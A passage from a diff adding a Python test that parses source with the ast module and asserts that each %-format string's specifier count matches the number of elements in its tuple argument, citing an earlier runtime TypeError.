+            # one Constant for CPython 3.8+).
+            left = node.left
+            fmt = None
+            if isinstance(left, ast.Constant) and isinstance(left.value, str):
+                fmt = left.value
+            elif hasattr(ast, "Str") and isinstance(left, ast.Str):
+                fmt = left.s
+            if fmt is None:
+                continue
+            # Right side: a tuple literal — count its elements.
+            right = node.right
+            if not isinstance(right, ast.Tuple):
+                continue
+            arg_count = len(right.elts)
+            # Count %-specifiers.  Skip %% and %<flag><width>.<prec><conv>
+            # — we just need the conversion count.
+            # Strip %% first, then count % followed by anything.
+            spec_count = len(re.findall(
+                r"%(?:\(\w+\))?[-+ 0#]*\d*(?:\.\d+)?[hlL]?[diouxXeEfFgGcrsa]",
+                fmt.replace("%%", "")))
+            if spec_count != arg_count:
+                # Give the first ~60 chars of the format string so the
+                # failure can be located in the source.
+                snippet = fmt[:60].replace("\n", " ")
+                errors.append(
+                    "%%-spec count %d != tuple arity %d in %r..." % (
+                        spec_count, arg_count, snippet))
+        assert not errors, (
+            "format-string arity mismatches in DIRTYWRAP_SOURCE — these "
+            "raise TypeError at runtime and escape past every OSError "
+            "guard (as happened on s4hanadev run-2, where the "
+            "didn't-stick die() had 3 %%d/%%s but 2 args):\n  " +
+            "\n  ".join(errors))
